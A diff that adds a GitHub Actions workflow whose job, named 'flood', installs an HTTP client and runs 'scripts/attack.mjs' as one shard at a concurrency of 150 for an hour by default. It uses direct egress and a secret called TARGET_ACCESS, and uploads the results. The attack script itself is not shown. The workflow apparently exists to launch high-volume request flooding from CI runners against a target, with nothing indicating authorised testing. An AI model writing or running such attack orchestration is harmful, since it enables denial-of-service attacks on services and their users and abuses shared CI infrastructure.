@@ -1,0 +1,41 @@
+name: bifi-leigong-extra
+on:
+  workflow_dispatch:
+    inputs:
+      run_id:
+        description: "run id"
+        required: false
+        default: "bifi-20261230-1145"
+      duration_sec:
+        description: "duration seconds"
+        required: false
+        default: "3600"
+permissions:
+  contents: read
+concurrency:
+  group: bifi-leigong-extra
+  cancel-in-progress: false
+jobs:
+  flood:
+    name: leigong-extra
+    runs-on: ubuntu-latest
+    timeout-minutes: 75
+    env:
+      RUN_ID: ${{ inputs.run_id }}
+      DURATION_MS: ${{ format('{0}000', inputs.duration_sec) }}
+      CONCURRENCY: "150"
+      EGRESS_MODE: "direct"
+      TARGET_ACCESS: ${{ secrets.TARGET_ACCESS }}
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - run: npm i --no-save undici@6 >/dev/null
+      - run: node scripts/attack.mjs --shard 4
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: leigong-extra
+          path: result.json
+          retention-days: 1
